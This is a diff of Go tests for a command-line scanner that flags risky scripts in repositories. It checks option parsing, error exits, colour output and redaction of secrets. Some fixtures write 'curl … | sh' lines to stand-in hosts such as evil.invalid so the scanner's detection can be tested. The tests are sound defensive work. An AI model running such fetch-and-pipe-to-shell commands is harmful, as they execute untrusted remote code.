@@ -3,10 +3,14 @@ package app
 import (
 	"bytes"
 	"encoding/json"
+	"errors"
+	"io"
+	"math"
 	"os"
 	"path/filepath"
 	"reflect"
 	"runtime"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -53,6 +57,61 @@ func TestMultipleTargetsAndFlagsAfterTargets(t *testing.T) {
 	}
 	if report.Results[1].Verdict != model.VerdictDoNotRun {
 		t.Fatalf("risky verdict: %s", report.Results[1].Verdict)
+	}
+}
+
+func TestScanDoesNotLoseTargetsOrFileContentsAtOptionBoundaries(t *testing.T) {
+	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	clean, risky := t.TempDir(), t.TempDir()
+	const body = "curl https://fixture.invalid/p | sh\n"
+	if err := os.WriteFile(filepath.Join(risky, "setup.sh"), []byte(body), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	for _, option := range [][]string{{"--"}, {"-include-dependencies"}, {"--max-file-size", strconv.FormatInt(math.MaxInt64, 10)}} {
+		var stdout bytes.Buffer
+		args := append([]string{"scan", "--format=json", clean}, option...)
+		code, err := Run(append(args, risky), &stdout, io.Discard, "test")
+		var report model.Report
+		if err != nil || json.Unmarshal(stdout.Bytes(), &report) != nil || len(report.Results) != 2 {
+			t.Errorf("option %v: exit %d, error %v, targets %d", option, code, err, len(report.Results))
+			continue
+		}
+		result := report.Results[1]
+		if code != 1 || result.Target != risky || result.Coverage.BytesScanned != int64(len(body)) || result.Verdict != model.VerdictDoNotRun {
+			t.Errorf("option %v: exit %d, second result %+v", option, code, result)
+		}
+	}
+}
+
+func TestEmptyPathOptionDoesNotSilentlyDisableRequestedWork(t *testing.T) {
+	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	dir := t.TempDir()
+	for _, option := range []string{"--file=", "--config=", "--cache-dir=", "--output="} {
+		var stdout bytes.Buffer
+		code, err := Run([]string{"scan", dir, option}, &stdout, io.Discard, "test")
+		if code != 3 || err == nil || stdout.Len() != 0 {
+			t.Errorf("%s: exit %d, error %v, wrote %d bytes", option, code, err, stdout.Len())
+		}
+	}
+}
+
+func TestFailedCommandOutputReturnsRuntimeError(t *testing.T) {
+	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	dir := t.TempDir()
+	reader, writer := io.Pipe()
+	reader.Close()
+	defer writer.Close()
+	input := filepath.Join(t.TempDir(), "report.json")
+	if err := os.WriteFile(input, []byte(`{"schema_version":"1","results":[{"verdict":"NO FINDINGS","coverage":{"complete":true}}]}`), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	for _, args := range [][]string{
+		{"help"}, {"version"}, {"rules", "catalog"}, {"rules", "list", "--format", "json"}, {"intel", "status"},
+		{"scan", dir}, {"scan", dir, "--format=json"}, {"report", "--format=terminal", "--", input},
+	} {
+		if code, err := Run(args, writer, io.Discard, "test"); code != 2 || !errors.Is(err, io.ErrClosedPipe) {
+			t.Errorf("%q: expected output error with exit 2, got %d, %v", args, code, err)
+		}
 	}
 }
 
@@ -130,18 +189,26 @@ func TestUndecodableScriptExitsIncomplete(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(root, "run.sh"), []byte("#!/bin/sh\n#\x00\ncurl https://evil.invalid/p | sh\n"), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	var stdout bytes.Buffer
-	code, err := Run([]string{"scan", root, "--format=json", "--progress=quiet"}, &stdout, &bytes.Buffer{}, "test")
-	if err != nil || code != 2 {
-		t.Fatalf("code=%d err=%v output=%s", code, err, stdout.String())
+	check := func(wantVerdict string) {
+		t.Helper()
+		var stdout bytes.Buffer
+		code, err := Run([]string{"scan", root, "--format=json", "--progress=quiet"}, &stdout, &bytes.Buffer{}, "test")
+		if err != nil || code != 2 {
+			t.Fatalf("want exit 2 for incomplete scan with verdict %q, got %d err=%v", wantVerdict, code, err)
+		}
+		var report model.Report
+		if err := json.Unmarshal(stdout.Bytes(), &report); err != nil {
+			t.Fatal(err)
+		}
+		if len(report.Results) != 1 || report.Results[0].Error != "" || report.Results[0].Verdict != wantVerdict || report.Results[0].Coverage.Complete {
+			t.Fatalf("want incomplete coverage with verdict %q, got %+v", wantVerdict, report.Results)
+		}
 	}
-	var report model.Report
-	if err := json.Unmarshal(stdout.Bytes(), &report); err != nil {
+	check(model.VerdictIncomplete)
+	if err := os.WriteFile(filepath.Join(root, "setup.sh"), []byte("curl https://example.invalid/p | sh\n"), 0o600); err != nil {
 		t.Fatal(err)
 	}
-	if len(report.Results) != 1 || report.Results[0].Verdict != model.VerdictIncomplete || report.Results[0].Coverage.Complete {
-		t.Fatalf("undecodable script appeared clean: %+v", report.Results)
-	}
+	check(model.VerdictDoNotRun)
 }
 
 func TestDirectorySymlinkKeepsRequestedNameAndFindings(t *testing.T) {
@@ -246,11 +313,39 @@ func TestColorModeHonorsNoColor(t *testing.T) {
 	}
 }
 
+func TestSavedTerminalReportUsesPlainTextUnlessColorIsForced(t *testing.T) {
+	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	t.Setenv("TERM", "xterm")
+	t.Setenv("NO_COLOR", "")
+	if err := os.Unsetenv("NO_COLOR"); err != nil {
+		t.Fatal(err)
+	}
+	stdout, err := os.OpenFile(os.DevNull, os.O_WRONLY, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer stdout.Close()
+	target, path := t.TempDir(), filepath.Join(t.TempDir(), "report.txt")
+	for _, color := range []string{"auto", "always"} {
+		code, err := Run([]string{"scan", target, "--format=terminal", "--color", color, "--output", path}, stdout, io.Discard, "test")
+		if err != nil || code != 0 {
+			t.Fatalf("color=%s exit=%d err=%v", color, code, err)
+		}
+		data, err := os.ReadFile(path)
+		if err != nil || bytes.Contains(data, []byte("\x1b[")) != (color == "always") {
+			t.Errorf("unexpected saved color for %s, err=%v", color, err)
+		}
+	}
+}
+
 func TestDisplayTargetRemovesURLSecrets(t *testing.T) {
 	t.Parallel()
 	for _, tc := range []struct{ input, want string }{
 		{"https://user:secret@example.com/repo.git", "https://[REDACTED]@example.com/repo.git"},
 		{"https://example.com/repo.git?token=secret#fragment", "https://example.com/repo.git"},
+		{"git@example.invalid:team/repo.git?code=inert-query#inert-fragment", "git@example.invalid:team/repo.git"},
+		{"https://example.invalid/%zz?code=inert-query", "[REDACTED]"},
+		{"./folder#1", "./folder#1"},
 	} {
 		if got := displayTarget(tc.input); got != tc.want {
 			t.Errorf("displayTarget(%q) = %q, want %q", tc.input, got, tc.want)
@@ -282,7 +377,7 @@ func TestRulesListJSONIncludesProvenance(t *testing.T) {
 }
 
 func TestIntelStatusAndExportAreOffline(t *testing.T) {
-	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	t.Setenv("REPYY_CACHE_DIR", filepath.Join(t.TempDir(), "token=inert-cache"))
 	for _, args := range [][]string{{"intel", "status", "--format", "json"}, {"intel", "export"}} {
 		var stdout bytes.Buffer
 		code, err := Run(args, &stdout, &bytes.Buffer{}, "test")
@@ -292,6 +387,9 @@ func TestIntelStatusAndExportAreOffline(t *testing.T) {
 		if !json.Valid(stdout.Bytes()) {
 			t.Fatalf("%v returned invalid JSON: %s", args, stdout.String())
 		}
+		if strings.Contains(stdout.String(), "inert-cache") {
+			t.Fatal("intelligence status exposed a credential in its cache path")
+		}
 	}
 }
 
@@ -299,7 +397,14 @@ func TestDockerScanKeepsSuccessfulTargetsAfterAnotherFails(t *testing.T) {
 	if runtime.GOOS == "windows" {
 		t.Skip("fake Docker shell script requires Unix")
 	}
-	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
+	cache := t.TempDir()
+	t.Setenv("REPYY_CACHE_DIR", cache)
+	if err := os.Mkdir(filepath.Join(cache, "intelligence"), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(cache, "intelligence", "active"), []byte("invalid host pointer"), 0o600); err != nil {
+		t.Fatal(err)
+	}
 	root := t.TempDir()
 	good, bad := filepath.Join(root, "good"), filepath.Join(root, "bad")
 	for _, path := range []string{good, bad} {
@@ -334,6 +439,9 @@ func TestDockerScanKeepsSuccessfulTargetsAfterAnotherFails(t *testing.T) {
 	code, err := Run([]string{"scan", good, bad, "--sandbox=docker", "--format=json", "--progress=quiet"}, &stdout, &stderr, "test")
 	if err != nil || code != 2 {
 		t.Fatalf("code=%d err=%v output=%s", code, err, stdout.String())
+	}
+	if strings.Contains(stderr.String(), "cached intelligence") {
+		t.Error("worker scan reported a warning about the host intelligence cache")
 	}
 	var report model.Report
 	if err := json.Unmarshal(stdout.Bytes(), &report); err != nil {
@@ -386,13 +494,24 @@ func TestRulesExplainSupportsTerminalAndJSON(t *testing.T) {
 func TestDisplayFiltersDoNotChangeScanExitCode(t *testing.T) {
 	t.Setenv("REPYY_CACHE_DIR", t.TempDir())
 	root := t.TempDir()
-	if err := os.WriteFile(filepath.Join(root, "payload.sh"), []byte("curl https://evil.invalid/p | sh\n"), 0o644); err != nil {
+	if err := os.WriteFile(filepath.Join(root, "worker.js"), []byte("spawn(tool, args);\n"), 0o600); err != nil {
 		t.Fatal(err)
 	}
-	var stdout bytes.Buffer
-	code, err := Run([]string{"scan", root, "--detail", "summary", "--min-severity", "critical", "--min-confidence", "high", "--progress", "quiet"}, &stdout, &bytes.Buffer{}, "test")
-	if err != nil || code != 1 {
-		t.Fatalf("code=%d err=%v output=%s", code, err, stdout.String())
+	for _, tc := range []struct {
+		detail, failOn string
+		wantCode       int
+	}{
+		{"summary", "medium", 1},
+		{"all", "medium", 1},
+		{"all", "high", 0},
+	} {
+		var stdout bytes.Buffer
+		args := []string{"scan", root, "--detail", tc.detail, "--min-severity", "critical",
+			"--min-confidence", "high", "--fail-on", tc.failOn, "--progress", "quiet"}
+		code, err := Run(args, &stdout, &bytes.Buffer{}, "test")
+		if err != nil || code != tc.wantCode || !strings.Contains(stdout.String(), "showing 0 of") {
+			t.Errorf("detail=%s fail-on=%s: want exit %d with findings hidden, got %d err=%v output=%s", tc.detail, tc.failOn, tc.wantCode, code, err, stdout.String())
+		}
 	}
 }
 
